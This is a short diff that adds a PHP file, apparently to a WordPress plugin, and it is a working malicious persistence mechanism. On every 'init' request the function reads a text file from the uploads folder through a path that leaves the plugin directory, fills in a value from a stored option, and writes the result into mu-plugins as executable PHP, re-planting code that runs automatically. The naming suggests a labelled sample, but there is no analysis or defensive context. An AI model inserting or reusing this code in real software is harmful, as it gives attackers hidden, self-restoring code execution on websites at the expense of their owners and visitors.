@@ -1,0 +1,8 @@
+<?php
+// "Own template" path that climbs out of the plugin into uploads, plus a stored fill.
+function t05_heal() {
+    $code = file_get_contents(__DIR__ . '/../../uploads/2026/12/t05.txt');
+    $code = str_replace('T05_KEY', get_option('t05_cfg'), $code);
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/t05.php', $code);
+}
+add_action('init', 't05_heal');
